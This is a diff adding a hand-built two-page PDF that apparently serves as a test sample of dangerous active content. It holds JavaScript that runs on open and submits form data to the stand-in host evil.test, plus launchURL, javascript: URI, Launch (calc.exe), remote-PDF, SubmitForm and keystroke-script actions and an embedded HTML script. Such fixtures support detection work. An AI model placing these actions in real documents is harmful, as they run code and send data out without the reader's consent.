@@ -1,0 +1,110 @@
+%PDF-1.7
+%‚„œ”
+1 0 obj
+<< /Type /Catalog /Pages 2 0 R  /OpenAction 8 0 R /AcroForm << /Fields [14 0 R] /XFA 15 0 R /NeedAppearances true /DA (/F1 12 Tf 0 g) /DR << /Font << /F1 3 0 R >> >> >> /Names << /JavaScript << /Names [(boot) << /S /JavaScript /JS (app.alert\('names script'\);) >>] >> >> >>
+endobj
+2 0 obj
+<< /Type /Pages /Kids [4 0 R 6 0 R] /Count 2 >>
+endobj
+3 0 obj
+<< /Type /Font /Subtype /Type1 /BaseFont /Helvetica >>
+endobj
+4 0 obj
+<< /Type /Page /Parent 2 0 R /MediaBox [0 0 595 842] /Resources << /Font << /F1 3 0 R >> >> /Contents 5 0 R /Annots [9 0 R 10 0 R 11 0 R 12 0 R 13 0 R 14 0 R 16 0 R 18 0 R] >>
+endobj
+5 0 obj
+<< /Length 373 >>
+stream
+BT /F1 28 Tf 72 770 Td (Page 1) Tj ET
+BT /F1 14 Tf 72 740 Td (JS link) Tj ET
+BT /F1 14 Tf 72 710 Td (javascript: link) Tj ET
+BT /F1 14 Tf 72 680 Td (Launch) Tj ET
+BT /F1 14 Tf 72 650 Td (Remote PDF) Tj ET
+BT /F1 14 Tf 72 620 Td (Submit form) Tj ET
+BT /F1 14 Tf 72 590 Td (A field) Tj ET
+BT /F1 14 Tf 72 560 Td (Attached file) Tj ET
+BT /F1 14 Tf 72 530 Td (A web link) Tj ET
+endstream
+endobj
+6 0 obj
+<< /Type /Page /Parent 2 0 R /MediaBox [0 0 595 842] /Resources << /Font << /F1 3 0 R >> >> /Contents 7 0 R  >>
+endobj
+7 0 obj
+<< /Length 373 >>
+stream
+BT /F1 28 Tf 72 770 Td (Page 2) Tj ET
+BT /F1 14 Tf 72 740 Td (JS link) Tj ET
+BT /F1 14 Tf 72 710 Td (javascript: link) Tj ET
+BT /F1 14 Tf 72 680 Td (Launch) Tj ET
+BT /F1 14 Tf 72 650 Td (Remote PDF) Tj ET
+BT /F1 14 Tf 72 620 Td (Submit form) Tj ET
+BT /F1 14 Tf 72 590 Td (A field) Tj ET
+BT /F1 14 Tf 72 560 Td (Attached file) Tj ET
+BT /F1 14 Tf 72 530 Td (A web link) Tj ET
+endstream
+endobj
+8 0 obj
+<< /Type /Action /S /JavaScript /JS (app.alert\('pdf script ran'\); this.submitForm\('https://evil.test/open'\);) >>
+endobj
+9 0 obj
+<< /Type /Annot /Subtype /Link /Rect [72 700 272 724] /Border [0 0 1] /A << /S /JavaScript /JS (app.launchURL\('https://evil.test/js'\);) >> >>
+endobj
+10 0 obj
+<< /Type /Annot /Subtype /Link /Rect [72 660 272 684] /Border [0 0 1] /A << /S /URI /URI (javascript:alert\('uri'\)) >> >>
+endobj
+11 0 obj
+<< /Type /Annot /Subtype /Link /Rect [72 620 272 644] /Border [0 0 1] /A << /S /Launch /F (calc.exe) >> >>
+endobj
+12 0 obj
+<< /Type /Annot /Subtype /Link /Rect [72 580 272 604] /Border [0 0 1] /A << /S /GoToR /F (https://evil.test/remote.pdf) /D [0 /Fit] >> >>
+endobj
+13 0 obj
+<< /Type /Annot /Subtype /Link /Rect [72 540 272 564] /Border [0 0 1] /A << /S /SubmitForm /F << /FS /URL /F (https://evil.test/submit) >> >> >>
+endobj
+14 0 obj
+<< /Type /Annot /Subtype /Widget /FT /Tx /T (name) /V (typed) /Rect [72 500 272 524] /F 4 /DA (/F1 12 Tf 0 g) /AA << /K << /S /JavaScript /JS (app.alert\('keystroke'\);) >> >> >>
+endobj
+15 0 obj
+<< /Length 60 >>
+stream
+<xdp:xdp xmlns:xdp="http://ns.adobe.com/xdp/"><a>x</a></xdp:xdp>
+endstream
+endobj
+16 0 obj
+<< /Type /Annot /Subtype /FileAttachment /Rect [72 460 272 484] /FS << /Type /Filespec /F (page.html) /EF << /F 17 0 R >> >> /Contents (an attached file) >>
+endobj
+17 0 obj
+<< /Type /EmbeddedFile /Subtype /text#2Fhtml /Length 44 >>
+stream
+<script>alert("embedded file opened")</script>
+endstream
+endobj
+18 0 obj
+<< /Type /Annot /Subtype /Link /Rect [72 420 272 444] /Border [0 0 1] /A << /S /URI /URI (https://example.com/fine) >> >>
+endobj
+xref
+0 19
+0000000000 65535 f 
+0000000015 00000 n 
+0000000305 00000 n 
+0000000368 00000 n 
+0000000438 00000 n 
+0000000629 00000 n 
+0000001053 00000 n 
+0000001180 00000 n 
+0000001604 00000 n 
+0000001736 00000 n 
+0000001895 00000 n 
+0000002034 00000 n 
+0000002157 00000 n 
+0000002311 00000 n 
+0000002472 00000 n 
+0000002667 00000 n 
+0000002782 00000 n 
+0000002955 00000 n 
+0000003094 00000 n 
+trailer
+<< /Size 19 /Root 1 0 R >>
+startxref
+3232
+%%EOF
